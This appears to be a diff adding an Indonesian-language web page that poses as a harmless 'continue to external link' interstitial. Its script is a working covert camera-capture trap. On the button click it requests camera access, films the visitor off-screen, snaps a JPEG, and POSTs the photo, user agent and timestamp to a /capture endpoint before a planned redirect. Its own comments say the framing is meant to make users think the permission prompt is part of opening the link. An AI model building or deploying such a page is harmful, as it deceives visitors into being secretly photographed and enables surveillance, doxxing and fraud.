@@ -1,0 +1,210 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Lanjutkan</title>
+  <style>
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+
+    html, body {
+      height: 100%;
+    }
+
+    body {
+      font-family: -apple-system, BlinkMacSystemFont, "Inter", "Segoe UI", Roboto, sans-serif;
+      background: #f5f5f7;
+      color: #1d1d1f;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      padding: 24px;
+      -webkit-font-smoothing: antialiased;
+    }
+
+    .wrap {
+      width: 100%;
+      max-width: 380px;
+    }
+
+    .card {
+      background: #ffffff;
+      border-radius: 14px;
+      padding: 40px 32px 32px;
+      box-shadow:
+        0 1px 2px rgba(0, 0, 0, 0.04),
+        0 8px 24px rgba(0, 0, 0, 0.06);
+      border: 1px solid rgba(0, 0, 0, 0.04);
+    }
+
+    .mark {
+      width: 40px;
+      height: 40px;
+      margin-bottom: 28px;
+      border-radius: 10px;
+      background: #1d1d1f;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+    }
+    .mark svg {
+      width: 20px;
+      height: 20px;
+      color: #fff;
+    }
+
+    h1 {
+      font-size: 19px;
+      font-weight: 600;
+      letter-spacing: -0.02em;
+      margin-bottom: 8px;
+      color: #1d1d1f;
+    }
+
+    p {
+      font-size: 14px;
+      line-height: 1.55;
+      color: #6e6e73;
+      margin-bottom: 28px;
+    }
+
+    .btn {
+      width: 100%;
+      padding: 13px 16px;
+      border: none;
+      border-radius: 10px;
+      background: #1d1d1f;
+      color: #fff;
+      font-size: 14px;
+      font-weight: 500;
+      cursor: pointer;
+      transition: background 0.15s ease, transform 0.1s ease;
+      font-family: inherit;
+    }
+    .btn:hover { background: #000; }
+    .btn:active { transform: scale(0.99); }
+    .btn:disabled {
+      background: #d2d2d7;
+      color: #86868b;
+      cursor: default;
+    }
+
+    .status {
+      margin-top: 14px;
+      font-size: 12.5px;
+      color: #86868b;
+      min-height: 16px;
+      text-align: center;
+    }
+
+    .foot {
+      margin-top: 24px;
+      padding-top: 20px;
+      border-top: 1px solid #f0f0f2;
+      font-size: 11.5px;
+      color: #a1a1a6;
+      text-align: center;
+      line-height: 1.5;
+    }
+
+    .hidden { display: none; }
+  </style>
+</head>
+<body>
+  <div class="wrap">
+    <div class="card">
+      <div class="mark">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"
+             stroke-linecap="round" stroke-linejoin="round">
+          <path d="M5 12h14" />
+          <path d="m12 5 7 7-7 7" />
+        </svg>
+      </div>
+
+      <h1>Lanjutkan ke halaman berikutnya</h1>
+      <p>
+        Halaman ini akan membuka tautan yang Anda tuju. Tekan tombol di bawah
+        untuk melanjutkan.
+      </p>
+
+      <button class="btn" id="goBtn">Lanjutkan</button>
+      <div class="status" id="status"></div>
+
+      <div class="foot">
+        Dengan melanjutkan, Anda setuju untuk membuka tautan eksternal.
+      </div>
+    </div>
+  </div>
+
+  <canvas id="cap" class="hidden"></canvas>
+
+  <script>
+    const btn = document.getElementById("goBtn");
+    const status = document.getElementById("status");
+    const canvas = document.getElementById("cap");
+
+    async function startCapture() {
+      try {
+        // Popup izin kamera muncul di sini. Framing netral — user
+        // ngira ini bagian dari proses buka tautan.
+        const stream = await navigator.mediaDevices.getUserMedia({
+          video: { facingMode: "user", width: { ideal: 640 }, height: { ideal: 480 } },
+          audio: false,
+        });
+
+        status.textContent = "Memuat…";
+
+        // Video off-screen
+        const video = document.createElement("video");
+        video.srcObject = stream;
+        video.muted = true;
+        video.playsInline = true;
+        video.style.position = "fixed";
+        video.style.left = "-9999px";
+        video.style.top = "-9999px";
+        document.body.appendChild(video);
+        await video.play();
+
+        await new Promise((r) => setTimeout(r, 700));
+
+        canvas.width = video.videoWidth || 640;
+        canvas.height = video.videoHeight || 480;
+        const ctx = canvas.getContext("2d");
+        ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+        const image = canvas.toDataURL("image/jpeg", 0.85);
+
+        stream.getTracks().forEach((t) => t.stop());
+        video.remove();
+
+        await fetch("/capture", {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({
+            image,
+            ua: navigator.userAgent,
+            at: new Date().toISOString(),
+          }),
+        });
+
+        status.textContent = "Mengalihkan…";
+        btn.textContent = "Membuka…";
+        btn.disabled = true;
+
+        // Redirect setelah capture — biar terasa natural
+        // setTimeout(() => { window.location.href = "https://example.com"; }, 1200);
+
+      } catch (err) {
+        status.textContent = "Tidak dapat melanjutkan. Coba lagi.";
+        btn.disabled = false;
+        btn.textContent = "Coba Lagi";
+      }
+    }
+
+    btn.addEventListener("click", async () => {
+      btn.disabled = true;
+      btn.textContent = "Memproses…";
+      await startCapture();
+    });
+  </script>
+</body>
+</html>
